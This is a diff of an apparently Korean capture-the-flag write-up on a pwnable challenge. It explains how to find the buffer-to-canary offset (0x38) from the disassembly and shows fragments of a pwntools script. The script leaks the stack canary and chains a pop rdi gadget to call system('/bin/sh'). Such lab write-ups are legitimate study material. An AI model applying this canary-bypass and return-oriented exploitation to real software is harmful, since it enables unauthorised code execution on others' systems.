@@ -19,11 +19,9 @@ PIE,Full RELRO를 제외한 보호 기법들이 걸려있다.
 하지만 system() 함수를 사용하여 system@plt 주소가 있고, “/bin/sh” 문자열이 남아 있으며, 결정적으로 카나리 릭 및 bof가 가능하여 카나리를 릭하고 bof로 system(”/bin/sh”) 호출이 가능하다.
 # Exploit
 ![disas canary](29b01784ad.png)
-패딩 값을 알기 위해서 
-<empty-block/>
+함수 프롤로그를 보면 지역 변수 공간을 0x40을 할당하고 카나리를 `rbp-0x8` 에 할당하는 것을 알 수 있고,
 ![disas setting buf](e5a50d1ce4.png)
-<empty-block/>
-<empty-block/>
+buf는 `rbp-0x40`에 할당하는 것을 알 수 있다, 따라서 buf ↔ 카나리의 차이는 0x38 크기의 차이가 난다.
 ```python
 from pwn import *
 
@@ -44,7 +42,7 @@ payload = (b'A'*0x38)+leaked+(b'A'*0x8)+pop_rdi_ret+binsh+ret+system
 p.sendline(payload)
 p.interactive()
 ```
-<empty-block/>
+따라서 버퍼를 채우는 패딩 값과, 릭한 카나리 값, rbp 패딩, “/bin/sh”을 rdi에 넣는 pop rdi; ret 어셈블리 코드의 주소, “/bin/sh” 문자열 주소
 ![](7ab0c93cf6.png)
 <empty-block/>
 <empty-block/>
